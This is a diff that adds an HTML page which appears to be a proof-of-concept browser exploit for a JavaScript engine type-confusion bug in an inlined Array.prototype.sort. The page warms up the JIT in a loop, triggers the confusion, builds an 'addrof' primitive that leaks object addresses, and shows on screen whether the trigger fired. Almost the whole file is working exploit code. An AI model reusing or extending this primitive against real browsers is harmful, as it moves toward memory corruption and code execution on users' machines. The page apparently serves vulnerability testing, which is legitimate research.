@@ -1,0 +1,48 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>exp3</title>
+<style>body{background:#fff;color:#000;font-family:"Courier New",monospace;font-weight:bold;margin:10px}
+.big{font-size:22px;white-space:pre}.id{font-size:34px;background:#000;color:#fff;padding:5px}
+.ok{font-size:60px;background:#000;color:#0f0;padding:8px;display:inline-block;margin-top:10px}</style>
+</head><body>
+<div class="id" id="jid">EXP3-...</div>
+<div class="big" id="s"></div>
+<div class="ok" id="r" style="display:none">CONFUSED</div>
+<script>
+document.getElementById("jid").textContent = "EXP3-" + Math.random().toString(36).slice(2,8).toUpperCase();
+var log = [];
+function st(t){ log.push(t); document.getElementById("s").textContent = log.join("\n"); }
+
+// CVE-2026-85046: inlined Array.prototype.sort elements-kind confusion
+// (PoC from jamezx32/CVE-2026-85046, logic from Serotav writeup)
+function confuse(arr){
+    function compare(){ arr.fill(0); return 0 }
+    arr.sort(compare);
+}
+for (let i = 0; i < 2000; i++){
+    confuse([6,9,4,2,0]);
+    confuse([{},{},{}]);
+}
+
+function addrof(target) {
+  let sacrificial = [target,target];
+  confuse(sacrificial);
+  return (Number(String(sacrificial).split(',')[0]) << 1) | 1
+}
+
+try {
+  let bad = [{},{}];
+  confuse(bad);
+  var s = String(bad);
+  st("String(bad)=" + s);
+  if (/[0-9]{4,}/.test(s)) {
+    var a = addrof({});
+    st("addrof=0x" + a.toString(16));
+    document.getElementById("r").style.display = "inline-block";
+    st("TRIGGER FIRED");
+  } else {
+    st("NO CONFUSION (benign render)");
+  }
+} catch (e) { st("err " + e.message); }
+st("DONE");
+document.title = "DONE-EXP3";
+</script></body></html>
